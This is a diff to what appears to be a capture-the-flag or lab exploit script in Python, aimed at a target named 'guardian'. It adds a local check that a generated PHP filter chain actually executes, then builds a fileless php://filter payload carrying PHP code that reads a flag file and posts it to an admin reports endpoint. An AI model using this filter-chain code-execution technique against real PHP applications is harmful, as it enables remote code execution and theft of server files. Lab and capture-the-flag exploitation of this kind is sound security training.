@@ -5,6 +5,8 @@ import base64
 import html
 import json
 import queue
+import os
+import subprocess
 import re
 import tempfile
 import threading
@@ -275,9 +277,23 @@ def create_admin_through_browser_review(
 
 
 def obtain_web_identity_flag(admin: requests.Session) -> None:
+    probe_code = "<?php echo 'GUARDIAN_FILTER_CHAIN_OK'; ?>"
+    probe_chain = generate_wrap_chain("/dev/null", prefix=probe_code)
+    probe = subprocess.run(
+        ["php", "-d", "allow_url_include=1", "-r", "include(getenv('GUARDIAN_FILTER_CHAIN'));"],
+        capture_output=True,
+        text=True,
+        timeout=30,
+        env={**os.environ, "GUARDIAN_FILTER_CHAIN": probe_chain},
+        check=False,
+    )
+    check(
+        probe.returncode == 0 and "GUARDIAN_FILTER_CHAIN_OK" in probe.stdout,
+        "generated PHP filter chain executes under the target PHP 8.1 runtime",
+    )
     php_code = "<?php echo file_get_contents('/var/lib/guardian/flags/web.txt'); ?>"
-    chain = generate_wrap_chain("php://temp", prefix=php_code)
-    check(chain.startswith("php://filter/") and "resource=php://temp" in chain,
+    chain = generate_wrap_chain("/dev/null", prefix=php_code)
+    check(chain.startswith("php://filter/") and "resource=/dev/null" in chain,
           "independent attacker generates a fileless PHP filter-chain payload")
     response = admin.post(
         PORTAL + "/admin/reports.php",
